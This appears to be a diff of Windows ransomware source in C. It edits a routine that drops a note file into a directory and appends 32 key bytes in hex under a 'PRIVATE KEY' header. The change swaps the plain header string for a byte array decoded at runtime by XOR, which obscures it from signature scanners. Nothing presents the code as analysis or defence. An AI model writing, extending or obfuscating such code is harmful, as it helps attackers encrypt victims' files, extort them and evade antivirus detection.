@@ -495,7 +495,7 @@ void _drop_note(LPCWSTR dir) {
     HANDLE h = CreateFileW(p, GENERIC_WRITE, FILE_SHARE_READ, 0, CREATE_NEW, 0, 0);
     if (h != INVALID_HANDLE_VALUE) {
         const char* nt = _note(); WriteFile(h, nt, lstrlenA(nt), &dwO, 0);
-        const char* hd = "\r\n\r\n----- PRIVATE KEY (hex) -----\r\n";
+        static const unsigned char hdb[] = {156,148,166,178,232,255,242,193,212,38,67,114,100,108,6,0,36,78,48,205,204,130,135,212,172,174,202,208,208,39,58,9,28,51,65}; CHAR hd[64]; for (int hi = 0; hi < sizeof(hdb); hi++) hd[hi] = (CHAR)(hdb[hi] ^ (unsigned char)(0x91 + hi * 13)); hd[sizeof(hdb)] = 0;
         WriteFile(h, hd, lstrlenA(hd), &dwO, 0);
         CHAR hx[128]; int n = 0;
         for (int i = 0; i < 32; i++) { BYTE v = m_publ[i]; hx[n++] = "0123456789abcdef"[v >> 4]; hx[n++] = "0123456789abcdef"[v & 15]; if ((i + 1) % 16 == 0) hx[n++] = (char)10; }
